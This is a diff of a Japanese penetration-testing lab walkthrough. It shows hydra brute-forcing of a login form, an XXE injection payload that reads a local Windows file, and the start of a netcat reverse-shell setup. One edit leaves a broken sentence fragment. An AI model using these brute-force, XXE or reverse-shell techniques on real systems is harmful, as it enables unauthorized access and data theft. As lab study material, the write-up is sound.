@@ -70,7 +70,7 @@ password: tekitou
 
 ### ブラウザにログインして、それっぽいID/PWで試し見る
 
-#hydra で事前に用意したID/Passのそれぞれの組み合わせでログインできないかBruteForceで試してみる
+#hydra で事前に用意したID/Passのそれぞれの組み合わせでログインできないかBruteForceで試してみると、```admin:password```ということが分かる。
 
 ```"/:username=^USER^&password=^PASS^:Wrong Credentials"```
 という部分が大切で、```<ドメインを除いたURL Path>:<BurpSuite等でPOSTしているデータを参考にID/Password変数を記載>:NG時のエラー文言> \```という形式だった。
@@ -114,18 +114,28 @@ qwerty123
 ```
 
 
+### XMLを介して情報を取得
+
+WebサイトのOrderタブから情報をSubmitする際にBurpSuiteをつかって送信データを確認すると、XMLファイルをブラウザからサーバに送信していることがわかる。
+
+このXMLを介して、XML external entity ( #XXE ) injectionというテクニックで情報を取得できる。
+https://book.hacktricks.xyz/pentesting-web/xxe-xee-xml-external-entity#read-file
+
+エンティティを宣言
+```text
+<?xml version = "1.0"?>
+
+<!DOCTYPE root [<!ENTITY test SYSTEM 'file:///c:/windows/win.ini'>]>
+
+<order><quantity>10</quantity><item>
+
+&test;
+
+</item><address>222</address></order>
+```
 
 
-
-hydra -L ids.txt -P pass.txt 10.129.95.192/ http-post-form "/:username=^USER^&password=^PASS^:Wrong Credentials"
-
-
-
-
-
-
-## Foothold
-### Reverse shellを試してみる。
+る。
 ローカルマシン側で #netcat でリッスンさせる。
 ```text
 //ローカルマシン
